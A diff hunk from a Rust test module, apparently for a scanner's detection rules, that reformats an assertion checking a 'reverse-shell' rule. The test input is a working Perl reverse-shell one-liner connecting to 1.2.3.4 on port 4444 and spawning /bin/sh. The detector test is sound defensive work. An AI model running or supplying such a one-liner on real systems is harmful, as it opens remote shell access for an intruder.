@@ -1058,7 +1058,9 @@ mod tests {
     #[test]
     fn perl_socket_shell() {
         let t = r#"perl -e 'use Socket;socket(S,PF_INET,SOCK_STREAM,0);connect(S,sockaddr_in(4444,inet_aton("1.2.3.4")));open(STDIN,">&S");exec("/bin/sh -i");'"#;
-        assert!(rules_hit(t, Kind::Script).iter().any(|(r, _)| *r == "reverse-shell"));
+        assert!(rules_hit(t, Kind::Script)
+            .iter()
+            .any(|(r, _)| *r == "reverse-shell"));
     }
 
     #[test]
